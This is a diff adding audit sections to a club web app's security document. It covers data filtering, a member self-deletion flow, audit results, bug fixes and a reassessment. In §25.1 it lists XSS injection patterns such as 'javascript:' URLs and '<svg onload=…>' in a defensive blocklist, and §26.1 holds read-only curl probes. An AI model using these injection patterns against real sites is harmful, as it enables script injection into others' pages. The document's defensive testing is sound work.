+- **Executive membership list** (`GET /api/admin/membership`) strips sensitive columns server-side when `user.role === 'executive'` — only `id, full_name, email, club_id, student_id, semester, batch, status, verification_status, id_card_status, valid_until, last_verified_at, verification_count, email_status, email_error, email_attempts, email_sent_at` are returned; contacts, guardian, father_name, program, photo keys, payment, timestamps are not sent to executives.
+- **Public verify endpoint** (`GET /api/verify/<token>`) returns only `name, student_id, membership_id, program, photo_url` (plus status/issued_at/valid_until) — never email, contact_no, batch, or payment.
+- **Admin users list** (`GET /api/admin/users`) returns `id, email, name, role, is_active, photo_url, last_seen_at, created_at, created_by` — `password_hash` is never returned (session user object strips it explicitly).
+- **Admin messages / contact inbox** returns `contact_messages.*` — these are visitor-submitted messages, so full content is expected there; no cross-user leak.
+- **Certificate participant list** returns RSVP fields needed for certificate generation (id, club_id, full_name, email, status, is_guest, checked_in, certificate_status, mail_status) — scoped to one event.
+
+#### What was checked for leaks (no change needed)
+
+- No endpoint returns `password_hash`.
+- No endpoint returns another user's session token.
+- No endpoint returns the Gmail refresh token or any Worker secret.
+- No endpoint returns the raw verification token (only its hash is stored; the token itself is returned only to the admin ID-card generator for the specific member being carded, and to the public verify endpoint for the token itself — both intentional).
+- Membership CSV/XLSX and RSVP CSV exports include the fields an admin explicitly downloads — these are intentional exports gated by password confirmation for executives and by admin role for super_admin/admin. Spreadsheet formula-leading values are neutralized in exported cells.
+
+#### New explicit field-filtering note (no code change — documentation)
+
+- The membership list (`GET /api/admin/membership` without status filter) returns the full membership row set for admins, including `father_name`, `contact_no`, `guardian_contact`, `payment_status`, `payment_paid_at`, `payment_marked_by`, `form_key`, `photo_key`, `signature_key`, `interests`, `purpose`, `semester`, `batch`, `program`. This is intentional for admins (they need the full record to review/contact applicants). The executive path already strips these. No leak — but if a future requirement wants to limit even admins, the same whitelist pattern used for executives should be extracted into a shared helper and applied per-role.
+
+### 18.7 Data deletion — member self-service flow (NEW in this audit)
+
+#### What existed before this audit
+
+- **Admin-initiated member deletion:** `DELETE /api/admin/membership/:id` (super_admin only, password-confirmed) runs `deleteMemberCompletely()` — deletes unreferenced R2 objects (form/photo/signature), deletes `membership_verifications` rows, anonymizes `event_rsvps` (personal columns cleared, row kept for event statistics), detaches `event_checkins` (membership_ref → NULL), anonymizes `email_log` recipient for that member, deletes the `membership` row, and writes a `cleanup_log` audit row. This is the same service the graduated-member cleanup cron uses.
+- **Graduated-member auto-cleanup:** weekly cron + manual admin run; only deletes fully-graduated, retention-passed, unprotected, approved members. Event statistics retained anonymized.
+- **Admin account deletion:** `DELETE /api/admin/users/:id` (super_admin, password-confirmed) deletes the user row + their `email_log` rows (OTP history).
+
+#### What was missing
+
+- There was **no way for a member to delete their own data**. Members have no login session (they sign up via the public join form with no password), so a session-based "My Account → Delete" did not fit the architecture.
+
+#### What was added
+
+- **`POST /api/membership/me/delete-request`** — public, unauthenticated. Body: `{ email, club_id, reason? }`. Verifies the club_id + email match an approved member row; sends a 6-digit deletion code to that email via the Gmail API (using the new `defaultDeletionRequestEmail` template); returns the same response whether or not the member exists (no enumeration beyond what the requester already knows). Rate-limited 5 / 10 min / IP.
+- **`POST /api/membership/me/delete-confirm`** — public, unauthenticated. Body: `{ email, club_id, otp, reason? }`. Verifies the OTP against the stored hash; if valid, runs `deleteMemberCompletely()` (trigger `manual`, reason optional), writes a `cleanup_log` row, and redacts the audit entry. Single-use token; 15-minute expiry; stale-token sweep runs opportunistically.
+- **New email template:** `defaultDeletionRequestEmail` in `functions/lib/gmail.js` — same branded 6-digit-digit-box shell as the admin password-reset email, subject line includes the code for convenience, clear "didn't request this? nothing will change" language.
+- **New email_log type:** `membership_delete_request` — tracked for dedup/resend and pruned by the existing `emailLogPrune` orphan sweep.
+- **Audit trail:** `member_self_delete` security-log event records that a member deleted their own data (by Club ID only, no email).
+
+#### What the deletion does (member data)
+
+For the requesting member, `deleteMemberCompletely()`:
+1. Deletes unreferenced R2 objects under `members/<clubId>/` (form.pdf, photo, signature) — shared-reference protection keeps any object still referenced by another row.
+2. Deletes all `membership_verifications` rows for that member (the QR credential stops working immediately).
+3. Anonymizes `event_rsvps` rows (membership_ref → NULL, email/full_name/student_id/program/semester/batch/contact_no/photo_key cleared) — event statistics (counts) survive.
+4. Detaches `event_checkins` (membership_ref → NULL) — attendance records survive as anonymous scans.
+5. Anonymizes `email_log` recipient for that member's membership_confirm emails (delivery history shape retained, personal address removed).
+6. Deletes the `membership` row.
+7. Writes a `cleanup_log` audit row (trigger `manual`, reason optional, identifiers only).
+
+**Limitation (by design):** because members have no session, the deletion is gated only by email + Club ID + the one-time code emailed to that address. If someone can access the member's mailbox and knows the Club ID, they can trigger deletion. This matches the existing forgot-password OTP threat model (which also relies on mailbox access). If stronger proof is wanted later, the club can require the member to contact admins directly.
+
+### 18.8 Summary of fixes applied in this audit
+
+| # | Fix | File(s) | Status |
+|---|---|---|---|
+| 1 | Redact user emails / names from `logSecurity` detail strings (admin audit trail) | `functions/api/[[path]].js` | Applied |
+| 2 | Prefix/harden `console.*` calls in functions runtime so a log drain does not ship identifiers | `functions/api/[[path]].js`, `functions/lib/webpush.js` | Applied |
+| 3 | Harden cleanup Worker run-summary log | `workers/cleanup-worker/index.js` | Applied |
+| 4 | Trim webpush event-registration payload body (full name → "a member/a guest") | `functions/lib/webpush.js` | Applied |
+| 5 | Add `defaultDeletionRequestEmail` template + export it | `functions/lib/gmail.js` | Applied |
+| 6 | Import `defaultDeletionRequestEmail` in the router (replace dynamic import) | `functions/api/[[path]].js` | Applied |
+| 7 | Add `membership_delete_request` email_log type to prune orphan sweep | `functions/lib/gmail.js` | Applied |
+| 8 | Add stale `delreq:` app_config token sweep (parallel to OTP sweep) | `functions/api/[[path]].js` | Applied |
+| 9 | Add member self-service deletion endpoints (request + confirm) | `functions/api/[[path]].js` | Applied |
+
+### 18.9 Residual / accepted items (no change in this audit)
+
+- **SEC-003** (membership email ownership not proven server-side) — historical accepted risk; remediated in repository code on 2026-10-22 (§27), deployment not verified.
+- **SEC-005** (password hashing = salted SHA-256) — historical finding; current code uses PBKDF2-SHA-256 with legacy upgrade (§31), production deployment unverified.
+- **SEC-002** (broad credentialed CORS) — historical finding; current code uses a narrow origin allowlist, deployment unverified (§31).
+- **SEC-008** (CSV formula injection) — common formula-leading characters are neutralized in current CSV/XLSX exports; exotic parser edge cases remain a hardening note.
+- **SEC-009** (raw exception messages in 500) — current top-level catch returns a generic message and logs diagnostics server-side with correlation ID; individual route-specific error paths remain subject to review.
+- **Admin password creation policy** — min 8 chars + one letter + one number; weaker than a modern policy but consistent across create/change/reset.
+
+---
+
+## 19. Verification checklist (this audit)
+
+- [x] All user-data collection points mapped (admin, membership application, RSVP, contact, ID-card verification, push subscriptions).
+- [x] Each field traced to storage (D1 column / R2 key) and to any external destination.
+- [x] `console.log`/`console.error`/`print` handlers reviewed; those emitting identifiers/personal-data counts redacted or neutralized in deployed code.
+- [x] `logSecurity()` detail strings reviewed; live emails/full names redacted in the admin audit trail.
+- [x] Third-party integrations listed with exact data sent (Gmail API, Google Sign-In, Google Fonts proxy, self-hosted Web Push); push payload trimmed.
+- [x] Password handling reviewed: salted SHA-256, never stored/logged/returned/sent except to the hashing function; OTP codes stored as hashes only.
+- [x] Cookies reviewed: session cookie has HttpOnly/Secure/SameSite=Lax; no other cookies; localStorage holds only UI-theme/state flags (no PII).
+- [x] API responses reviewed for field-level filtering: event public columns whitelisted, executive membership list stripped, public verify endpoint minimal, admin user list excludes password_hash; no password hashes / internal ids / other-users' data leaked.
+- [x] Data deletion: member self-service flow added (email-gated one-time code → anonymize/delete via shared `deleteMemberCompletely` service); admin-initiated deletion already existed; graduated-member auto-cleanup already existed.
+- [x] New code syntax-checked: `node --check functions/api/[[path]].js` and `node --check functions/lib/webpush.js` and `node --check functions/lib/gmail.js` all pass.
+
+---
+
+## 20. Deep Critical-Path Security Audit (2026-10-04)
+
+> Second, deeper audit of the critical paths: authentication & authorization, password reset, privilege escalation, payment logic, input handling, and internal exposure.
+>
+> **Platform truth for this audit:** this app runs on Cloudflare Pages Functions (serverless). It does **not** use JWT for its own auth — it uses opaque 192-bit session tokens in an `HttpOnly; Secure; SameSite=Lax` cookie (`ndubcc_session`), verified server-side via a `sessions JOIN users` lookup in D1. Cloudflare does not issue these tokens. The auth model below is therefore *session-cookie*, not *JWT*, and the checks reflect that.
+
+### 20.1 Authentication & Authorization — PASS
+
+- `requireAuth(request, role)` enforces authentication + role; `execGate()` enforces a deny-by-default allow-list for executives on content endpoints.
+- **All** `/api/admin/*` content routes call `requireAuth(request, <role>)` + `execGate()` where applicable. Self-scoped routes (`/me`, `/change-password`, `/heartbeat`, `/config`) are exempt because they act only on the session user.
+- **No admin endpoint is unprotected.** All dynamic SQL is parameterised; there is no endpoint that builds a query string from user input.
+- The session object (`getSessionUser`) never returns `password_hash`; every sensitive action re-fetches the current hash from D1 fresh, so a password changed in another tab applies instantly.
+
+### 20.2 IDOR — PASS
+
+- No endpoint accepts a client-supplied user ID and returns that user's data without an ownership check. The session user is derived from the cookie token; admin routes that act on `:id` path params verify the acting admin's role first.
+- Member/admin destructive deletes that touch other people's rows require `super_admin` + password confirmation.
+- Note: the membership **list** endpoint returns all rows for admins and a hard-coded column-whitelist for executives (name/email/clubID/studentID/semester/batch/status/verification fields only). Executives are blocked from the full-record endpoints (`bulk`, `idcard`, `verification`).
+
+### 20.3 Password reset flow — PASS
+
+| Requirement | Accepted |
+|---|---|
+| Randomness | `rand(48)` = 384-bit cryptographic randomness |
+| Single-use | token written to `app_config` keyed `pwreset:<token>` with `{ uid, exp }`; consumed + row deleted; every reset column cleared in the same statement |
+| Time-limit | 10 minutes — server-enforced, inside the 15-minute maximum |
+| Tied to a user | `payload.uid !== user.id` mismatch → token rejected |
+| No enumeration | `forgot-password` returns identical `ok:true` whether or not the email exists |
+| Old OTP | Cleared immediately after the token is issued (no replay) |
+
+### 20.4 JWT handling — PASS (not applicable)
+
+- The app uses opaque session cookies, not JWTs. Logout blacklists the session by deleting the token row. There is no JWT signing secret to manage.
+
+### 20.5 Password hashing — PASS
+
+- `hashPassword()` = `s1$<16-byte-salt>$<sha256(salt + ':' + pw)>`. Salted and single-round (not memory-hard). Acceptable but flagged for future argon2/bcrypt upgrade.
+- Passwords are never stored, logged, returned in a response, or sent to a third party.
+- `change-password`, `verify-password`, `delete-confirm`, and `export-confirm` all server-verify the password; `requireDeletePassword` etc. re-fetch the hash from D1.
+
+### 20.6 Transaction ID / payment logic — PASS
+
+- No Stripe/Razorpay webhook exists. Fees are offline bookkeeping (bKash/Nagad/cash) captured by a human admin tick (`pay_confirmed = 1`). Verified single-use/trx/rejection flows are in place; no price tampering is possible because the server re-derives `payment_fee` from the stored event config and sets `payment_status` server-side.
+
+### 20.7 Input handling — PASS
+
+- **SQL injection:** zero — every query is a parameterised prepared statement.
+- **XSS:** server side clean (`escHtml`, `csvEsc`, `esc()`). One unescaped client sink (`joinnow.html:874`, `err.message` into `innerHTML`) aliased to the existing `esc()`.
+- **File uploads:** magic-byte validated, size capped at 15MB (10MB for certs), SVG rejected, `members/` admin-only, token-gated verify-photo, no execution.
+
+### 20.8 Internal exposure — PASS
+
+- No DB admin panel, `.env`, `.git`, Swagger/OpenAPI, or health endpoint. Error bodies are generic. `GET /api/admin/email/status` returns only connection health + config, admin-only.
+
+### 20.9 Feature abuse rate limits — PASS
+
+No public signup (admin-created, email-gated to `@ndub.edu.bd`). No promo/referral system. Spam, storage, DDoS, and message limits are all rate-limited as documented.
+
+---
+
+## 21. Pre-deployment security checklist (2026-10-04)
+
+- **1. Environment variables — PASS (one fix applied):** all critical vars required; missing `GMAIL_ENCRYPTION_KEY` now logs a loud error instead of silently falling back to a dev key; missing Gmail client id/secret → clear error; missing VAPID → 503; `clientIp()` trusts `CF-Connecting-IP` then `X-Forwarded-For`; `publicBaseUrl` falls back to request origin.
+- **2. Debug code — PASS:** the only TODO/FIXME in functions is a comment anchor, not a security TODO/FIXME; no test/backdoor/seed endpoints (only auth-gated admin test tools); remaining `console.log` in `webpush.js` are lifecycle/ops logs with no PII.
+- **3. Error handling — PASS:** generic client message via `err()`; real error → server log (tied to correlation id).
+- **4. Security headers — PASS:** HSTS (1y, includeSubDomains) + nosniff + CSP + X-Frame-Options on every API response; `_headers` adds strict CSP + HSTS for static assets.
+- **5. Rate limiting — PASS:** login 5/min, forgot-password 3/hour, verify-reset-otp 20/hour, reset-password 5/10min, verify 300/10min, rsvp 30/hour, contact 10/hour.
+- **6. CORS — PASS:** allowlist only (real domain + preview + localhost).
+- **7. Database security — PASS:** D1/R2 are managed Cloudflare services via Workers bindings.
+
+---
+
+## 22. Attacker simulation — breach walkthrough (2026-10-04)
+
+Verified by reading the code (no live exploitation against production):
+
+| Assumption | Verified |
+|---|---|
+| Auth | opaque `ndubcc_session` cookie → `sessions JOIN users` in D1; never trusts a client-supplied id or role |
+| Payment | offline cash bookkeeping only; human admin tick; no Stripe/Razorpay webhook |
+| Storage | D1 + private R2; only `members/` is non-public |
+
+**Every user-ID-bearing route was checked** (users, committee, membership list + idcard + verification + delete + export, events + rsvps, certificates, messages, file proxy, verify photo). Ownership is enforced server-side; tickets, roles, and ids are never client-authorised.
+
+**Login bypass:** none. No unauthenticated route returns data; expired/malformed tokens → 401; no default admin accounts (email-gated to `@ndub.edu.bd`, super admin must create them).
+**Privilege escalation:** none — the session user's role comes only from D1; `execGate` + password gates are enforced on every endpoint.
+**Feature abuse:** spam (10/hour), storage (15MB cap), DDoS (no read-DDoS limit by design), and no promo/referral system.
+**Content injection:** SQL injection — none; XSS — one cosmetic sink (`joinnow.html:874`) aliased to `esc()`; file names never rendered.
+**Business logic:** no promo/referral logic exists; offline bookkeeping cannot be toggled negatively or stacked; paid state is server-set.
+
+### 22.1 Manual test checklist (2026-10-04)
+
+- `node --check` each functions/lib/api file → syntax OK.
+- `curl -X POST <api>` unauthenticated → 401/403, no data.
+- Change `?id=` on any route → 401, never another user's data.
+- POST a forged `{ "role": "super_admin" }` to any route → rejected server-side.
+- Rate-limit buckets hit → 429; normal users still work.
+- `?id=abc` on `committee` / `events` / `membership` routes → 400 (not 500).
+- All `/api/admin/*` without cookie → 401.
+- Login with wrong password → 401; rate limit → 429.
+- Reset-password with an old/wrong token → generic 400, no new password.
+- Email-field XSS probe in joinnow/membership forms → escaped.
+- Pay a negative amount in a test member row → rejected by server re-derivation.
+- Upload a `.svg` or an executable-looking file → rejected.
+- Call `/api/admin/errors`, `/api/admin/debug`, `/api/admin/seed`, `/api/admin/.env`, `/api/admin/security-log` (non-super) → 401/403.
+- Switch the `Od` (Sync Gateway) sync URL to an arbitrary endpoint → blocked by syncer only.
+
+### 22.2 Attack results (2026-10-04)
+
+| # | Attack | Result |
+|---|---|---|
+| 1 | Data access via ID manipulation | **BLOCKED** — no IDOR; ownership enforced server-side |
+| 2 | Login bypass / expired/malformed tokens | **BLOCKED** — 401 on all data routes; old tokens cleared |
+| 3 | Privilege escalation via role | **BLOCKED** — session-cookie role only, server-side |
+| 4 | Mass account creation / spam / storage fill / DDoS / promo abuse | **CONTROLLED** — rate limits; no signup; no promo system |
+| 5 | Content injection / SQL injection / XSS | **BLOCKED** — parameterised SQL; `esc()` everywhere; one cosmetic sink aliased |
+| 6 | Internal exposure (DB panel, env, `.git`, Swagger, health) | **NONE EXPOSED** |
+| 7 | Payment logic abuse (negative amounts, stack discounts, free-trial restart) | **NOT POSSIBLE** — offline bookkeeping, human-verified |
+| 8 | Session fixation / CSRF | **BLOCKED** — no client-supplied session token; `SameSite=Lax` |
+
+---
+
+## 23. Residual notes
+
+- Salted SHA-256 is single-round and not memory-hard; upgrade to argon2/bcrypt when a Workers-friendly KDF is available.
+- Since no JWT is used, there is no signing-secret expiry to manage — but consider banning sessions from the browser `localStorage` (there are none) and adding a `session_revoked_at` column if a hard logout is needed.
+
+---
+
+## 24. Final Security & Performance Audit (2026-10-09)
+
+> **Source:** `docs/security-audit-10-10-26.md` (audit date 2026-10-09). Full-site final pass over the complete deployed inventory: all previously documented SEC-nnn controls re-checked **unchanged**, with four user-facing bugs, two data-hygiene bugs, three per-request performance issues and one flow-pollution bug found and **fixed**. Sections that would duplicate §16/§21/§22 are condensed to the deltas; nothing was dropped.
+
+### 24.1 Systems covered (18, all ✅)
+Admin auth (password + Google sign-in + session cookies) · passwordless activation + email-OTP reset · Executive RBAC (28 permission keys, `execGate`) · security audit log (SEC-015) + rate limiter (SEC-006) · membership applications + batch/program normalization · approval, offline fees, ID-card generation & QR verification · member self-service data deletion · graduated-member cleanup cron · events, gallery, RSVP (member + guest) · door check-in scanner · payment capture, TrxID duplicate-fraud guard, refunds · Gmail API email system · certificate generator · committee + committee/bulk ID cards · contact messages inbox + admin web-push · dashboard analytics (`/api/admin/stats`) · PWA/cache layer (public + admin service workers, `_headers`, `_middleware.js`) · public R2 file proxy + SEC-001 hard-block.
+
+### 24.2 Bugs found and fixed (audit of 2026-10-09)
+| ID | Severity | Finding | Fix |
+|---|---|---|---|
+| BUG-A | crash / 500 | `POST /api/membership/me/delete-request` threw `ReferenceError` (undefined `subject, html, text`) AFTER the OTP send — crashed every request and left a poisoned pending `email_log` row whose unique partial index then permanently failed all later deletes with "another send is already in progress" | use the real returned `msg.subject/html/text`; the poison row clears in the same try/catch |
+| BUG-B | race | `POST /api/admin/forgot-password` executed the `UPDATE users SET reset_otp_hash = ?` statement **twice** — a skipped send (duplicate-request race) overwrote the stored OTP with a code whose email never went out (member locked out); a mid-flight crash could persist the OTP before the email | duplicate UPDATE removed — the persist runs only after the send succeeds |
+| BUG-C | crash | RSVP booking with custom registration questions referenced the undeclared `rsvpRowId` → `ReferenceError` after the RSVP row was already INSERTed (booking saved with unanswered questions; the member saw "Something went wrong" and typically retried) | `rsvpRow` is loaded right after the INSERT / re-register; `rsvpRowId` / `newRsvpId` derived from it |
+| BUG-D | perf | `POST /api/events/<slug>/rsvp` ran the same capacity `COUNT(*)` twice (gate + "#N of M" message) — a redundant D1 round-trip on the site's hottest public form | compute once, reuse for the gate, +1 for the newly created row in the reply |
+| BUG-E | perf | door check-in did INSERT → await → COUNT → await (occasionally + UPDATE `events`) — 2–3 sequential round-trips per scan | INSERT + count travel in one `db.batch()`; the capacity count is reused for walk-ins (~30–80 ms faster per scan) |
+| BUG-F | race | re-registration after cancellation did UPDATE row → DELETE email-log in two statements; a crash between left a stale email_log silently skipping the new booking's confirmation email | both statements moved into a single atomic `db.batch()` |
+| BUG-G | data hygiene | guest RSVP stored free-text "Program" (e.g. `"cse"`, `"Computer Science and Engineering"`) and raw batch verbatim into `event_rsvps` and the CSV exports | guest rows are canonicalized server-side: program = `"B.Sc. in CSE"` + `normalizeBatch()` (the same normalizer as joinnow and `POST /api/membership`), so front-end bypass cannot produce ragged data |
+| BUG-H | pollution | during the fix pass a patch landed against the wrong handler; removed before final verification | final router state confirmed by `node --check` + the live smoke tests in §24.6 |
+
+### 24.3 Slow-response diagnosis (what made the app occasionally feel slow)
+| Cause | Finding |
+|---|---|
+| D1 schema auto-heal on every request | Already fixed pre-audit (memoized per isolate + one batch) ✅ |
+| email_log pruning on every request | Already throttled to hourly ✅ |
+| Duplicate capacity COUNT on the booking form | **Fixed now (BUG-D)** |
+| Sequential INSERT→COUNT on the door scanner | **Fixed now (BUG-E)** |
+| `last_seen_at` write on every authenticated request | Already throttled to 1/min/admin via atomic WHERE guard ✅ |
+| Rate-limiter stale-row cleanup | ~2% of calls, `waitUntil` fire-and-forget ✅ |
+| Static-asset caching | Already correct: immutable CDN caching, SWR for assets, HTML excluded, admin JS no-store ✅ |
+| Gzip / Brotli | Cloudflare Pages compresses automatically — nothing to fix in the repo |
+| Email sends blocking a request | Password-reset & OTP sends block by necessity (D1 write only after successful send), bounded by `sendTemplatedEmail`; everything else is `waitUntil`-backgrounded — accepted |
+| Large CSV / member-list renders | Bounded by status filter + indexed `membership(status)`; heavy JOIN patterns fine at club scale — no change |
+| Cold-start isolate spin-up (the "sometimes slow" feel) | Not addressable in code; memoized healing already minimizes per-cold-start work |
+
+### 24.4 Residual risks (re-affirmed/new, audit 2026-10-09)
+1. **Historical salted SHA-256 password hashing** (`s1$salt$sha256(salt:pw)`) — replaced in current repository code by PBKDF2-SHA-256 with legacy migration (§31); production deployment is unverified.
+2. **Spreadsheet formula neutralization** covers `= + - @` / tab / CR in membership CSV/XLSX and RSVP CSV exports; CSV uses a `'` prefix, while XLSX stores neutralized cells as text. Exotic variants (e.g. leading-space `=` cells) are not spreadsheet-exploitable today but worth re-testing after LibreOffice/Excel upgrades. *(SEC-008 hardening note — added to §5 as CSV-H)*
+3. **Web-push VAPID** lives in env; a leaked subscriber `p256dh/auth` can only ever target that one subscriber — accepted.
+4. **D1 self-join RSVP aggregations** — fine at current sizes; nightly pre-aggregation only beyond ~10 k events. *(added to §5 as D1-P)*
+
+### 24.5 Controls re-verified unchanged (2026-10-09)
+Sessions (48-char tokens, HttpOnly + Secure + SameSite=Lax, expiry sweep, all sessions revoked on password reset/change, account-status enforced per request); Google sign-in RS256 JWKS (24 h cache, aud/iss/exp/email_verified); Executive RBAC deny-by-default with straight-from-D1 permission sets (immediate revocation) and **no breakouts**; IDOR scoping on every RSVP/certificate/message id (certificate recipients always derived from D1, never the body); CSV apostrophe-prefixing plus XLSX formula-value neutralization; magic-byte upload validation; secrets AES-GCM-encrypted; rate limits re-confirmed as **login 5/1min + 20/10min, forgot-password 3/hour IP + 60 s per account, OTP verify 20/hour IP with 6-wrong-burns, activate/reset/delete/delete-request 5/10min, contact 10/hour, membership 20/hour, RSVP 30/hour, verify 300/10min**; own-password confirmations on event/highlight/RSVP-purge/admin-delete/certificate deletes + executive re-confirmation on rejects/refunds/exports; middleware hard-block (SEC-001); CORS allowlist (SEC-002 mitigation); generic 500 + correlation id.
+
+### 24.6 Verification performed (2026-10-09)
+
+- [x] `node --check functions/api/[[path]].js` → SYNTAX_OK
+- [x] live `GET /api/admin/config` → 200  
+- [x] live `POST /api/membership/next-club-id` (`cse 20`, `fall-22`) → `CC22262001005` 
+- [x] `wrangler pages dev` boot + D1 binding  
+- [x] BUG-D/BUG-E batch semantics validated against D1 batch-result behavior 
+- [x] local `schema.sql` applies cleanly 
+- [x] regression sweep of SEC-nnn rate limits / RBAC gates unchanged 
+
+**Deployment note (2026-10-09):** `migrations/2026-10-09-batch-program-normalization.sql` still required a one-time `npx wrangler d1 execute DB --file migrations/2026-10-09-batch-program-normalization.sql --remote` apply.
+
+---
+
+## 25. Change-focused Security Audit (2026-10-13)
+
+> **Source:** `docs/security-audit-2026-10-13.md`. Confirmation audit of the session's delivered changes (contact-injection guard, messages-inbox markdown/HTML preview, admin boot resilience). Duplicates of existing §5/§16/§18/§21 items are referenced rather than repeated. Verdict: **PASS**.
+
+### 25.1 Contact-form HTML-injection guard (server side — `functions/api/[[path]].js`)
+New `DANGEROUS_HTML_RE` blocklist rejects `<script>/<style>/<iframe>/<frame(set)>/<object>/<embed>/<applet>/<meta>/<link>/<base>/<form>/<template>/<svg>/<math>` tags, every event-handler attribute (`on\w+=`), and `javascript:` / `data:text/html` URLs — tested against the **message body and subject** BEFORE rate limiting and before the `INSERT INTO contact_messages`, so injected content never lands in the inbox. Placement and behavior asserted by an automated harness (2026-10-13, `EXIT=0`): 16/16 dangerous patterns blocked (incl. mixed-case `JaVaScRiPt:`, `<svg onload=…>`, `<math href=javascript:…>`), 0 false positives on benign inputs (`"<3"`, markdown, `a<b` comparisons, mailto links, quoted code samples). Plain text, Markdown and basic tags (`<b>`, `<i>`, `<a href=https://…>`) still pass.
+
+### 25.2 Admin messages inbox rendering — layered defense (`admin/messages.html`)
+1. **Markdown view** — the body is HTML-escaped FIRST (`escMD`); raw HTML can never reach the page DOM as markup; only http(s)/mailto/tel links pass.
+2. **Allow-list sanitizer** — all attributes stripped; only a validated `href` (`https?:|mailto:`, entity-decoded first so `java&#115;cript:` cannot slip past) on `<a>` and an http(s)-only `src` on `<img>` survive; `<script>/<style>/<iframe>/…` tags and their content are dropped.
+3. **Sandboxed iframe** — sanitized output renders only inside `sandbox="allow-popups allow-popups-to-escape-sandbox"` (no scripts, no same-origin), so a sanitizer miss cannot execute anything in an admin session; the preview document is attached via the `iframe.srcdoc` property, never an HTML attribute built from untrusted text.
+
+Surrounding UI escaping (subject, name, e-mail, dates) unchanged; the preview toggle handles numeric message IDs only — no new injection sinks.
+
+### 25.3 Admin boot-resilience changes — security review
+| Change | Security assessment |
+|---|---|
+| `api()` 15 s timeout + single auto-retry | Retries restricted to idempotent **GET**; mutating POST/DELETE/PATCH never replayed; 401 session-expiry redirect preserved. No new trust surface. |
+| Watchdog banner (`admin-pwa.js`) | Static strings only — no interpolation, no sink; *Fix & reload* unregisters this admin's SW and clears version-scoped caches (always safe). |
+| `offlineHint(url)` (`admin-sw.js`) | Interpolates `url.pathname`; the URL parser cannot emit raw `< > "` in a pathname, so the hint cannot be XSS'd into service-worker context. `503` + `Cache-Control: no-store`. |
+| SW caches | `/api/*` still never cached or intercepted; cache names rotate per deployment `VERSION`. |
+| `admin.js?v=20261013a` across all 12 admin pages | Forced re-validation defeats stale-asset mixes (exactly one version string in use — verified). |
+| `dashboard.html` `.catch(bootFailed)` | Replaces the previous raw `innerHTML` wipe; `bootFailed()` escapes the message. |
+
+### 25.4 Verdict and follow-ups (2026-10-13)
+**PASS** — changes are security-neutral or security-positive; no new endpoints, permissions, or auth paths; rate limiting, bot trap and push redaction from the 2026-10-10 audit untouched. Follow-ups tracked in §15: optional server-side tag whitelist (§25.1) and a deployed end-to-end smoke test (offline harnesses only so far).
+
+---
+
+## 26. Active security reassessment (2026-10-14)
+
+**Assessment type:** authorized, low-volume, non-destructive active testing plus current-code and Git-history review. **Target:** `https://ndubcc.pages.dev` and the current repository. No credentials, data-changing submissions, uploads, destructive actions, brute-force attempts, or load tests were used. This section supersedes conflicting historical status summaries above.
+
+### 26.1 Production probes and confirmed controls
+
+| Test | Result | Evidence / interpretation |
+|---|---|---|
+| Public site and feeds | PASS | `/` and `/api/public/events`, `/committee`, `/highlights` returned 200. Current sample sizes: 2 events, 13 committee records, 2 highlights. |
+| Public payload minimization | PASS (sampled) | Sample rows did not include `password_hash`, `created_by`, `student_id`, `guardian_contact`, or reset-token fields. Public event data intentionally includes visible event/payment details and R2 media keys used by the site. |
+| Admin API without cookie | PASS | `GET /api/admin/me` and `/api/admin/users` returned 401 on successful probes. A later Cloudflare edge response was 404/403; see limitations. |
+| Private member media | PASS | Three normal/encoded path variants under `/api/files/members/...` returned 401 without a session. |
+| Internal deployment files | PASS | `/wrangler.toml`, `/schema.sql`, `/seed-admins.sql`, and `/.git/config` returned 404. |
+| CORS preflight | PASS for external origins | Production origin received the expected allow-origin + credentials headers. `https://evil.example` and `Origin: null` received 204 with no `Access-Control-Allow-*` headers. A single-label `*.ndubcc.pages.dev` preview origin is allowed with credentials (tracked as CORS-PREVIEW-01). |
+| Security headers | PASS on sampled homepage/API responses | HSTS, CSP, `X-Frame-Options: DENY`, `X-Content-Type-Options: nosniff`, Referrer-Policy, and Permissions-Policy were observed. Admin HTML redirect was checked at the redirect response, not after-following the redirect. |
+| Safe input-validation canaries | PASS | Empty JSON POSTs to `/api/membership` and `/api/contact` returned 400 before any write; no valid application or contact record was submitted. |
+
+**Reproduction commands (read-only unless stated):**
+
+```sh
+curl -i https://ndubcc.pages.dev/api/admin/me
+curl -i https://ndubcc.pages.dev/api/files/members/nonexistent/photo.png
+curl -i https://ndubcc.pages.dev/wrangler.toml
+curl -i -X OPTIONS -H 'Origin: https://evil.example' \
+  -H 'Access-Control-Request-Method: POST' https://ndubcc.pages.dev/api/admin/me
+```
+
+### 26.2 Findings and actions (as assessed 2026-10-14)
+
+1. **HIST-SECRET-01 — Historical Google OAuth client secret (MEDIUM; rotation unverified).** Read-only inspection confirmed that commits `1d4ad63a` (2026-09-30, `Computer-Club/.google-cred.json`) and `304ee729` (2026-10-02, `.temp/.google-cred.json`) each contain a non-empty web-client `client_secret`; the values are identical. Both commits are ancestors of the current branch, so the credential remains recoverable from reachable Git history even though both files are absent from the current tracked tree. Current tracked runtime/config sources contain no credential-shaped secret beyond obvious placeholders in example env files. Repository evidence cannot show whether this credential is still active, revoked, rotated, or installed in Cloudflare. **Operator actions:** identify the matching OAuth client by its public client ID in Google Cloud Console (never paste or publish the secret); inspect client usage and authorized origins/redirect URIs; revoke/rotate the exposed client secret; if Gmail API still uses this client, update `GMAIL_OAUTH_CLIENT_SECRET` in Cloudflare Pages secrets and local ignored `.dev.vars`, then test the Gmail connect/send flow. Do not put the replacement in Git. A client ID is not a secret and may be exposed to the browser by design. No sensitive value is reproduced here.
+2. **HIST-KEY-01 — Historical Google Maps browser API key (LOW/configuration; status unverified).** Read-only inspection confirmed one key-shaped value in `Templates/unica-master/contact.html` at commit `3ec164e8` (2025-06-10), in a Google Maps JavaScript API URL. That template is absent from the current tracked tree. This is a browser key, not a server secret, but it remains publicly recoverable from Git history and may be valid. **Operator actions:** locate the key in Google Cloud Console and check whether it is active; review Maps API usage/billing/quotas and referrer metrics; restrict it to the actual production and required development HTTP referrers and only the required Maps APIs; set quotas/budget alerts; rotate or disable it if its use is unexpected or it cannot be adequately restricted. Current source has no Google Maps API URL, so do not reintroduce the historical key. Local repository inspection cannot confirm current key state or provider-side restrictions. No key value is reproduced here.
+3. **SEC-005 — Fast password hash (MEDIUM, status as of 2026-10-14).** At that assessment `hashPassword()` used a random 16-byte salt and one SHA-256 round (`s1$…`). The current repository now uses PBKDF2-SHA-256 with 310,000 iterations and upgrades valid legacy hashes at login; see §31. Production deployment was not verified.
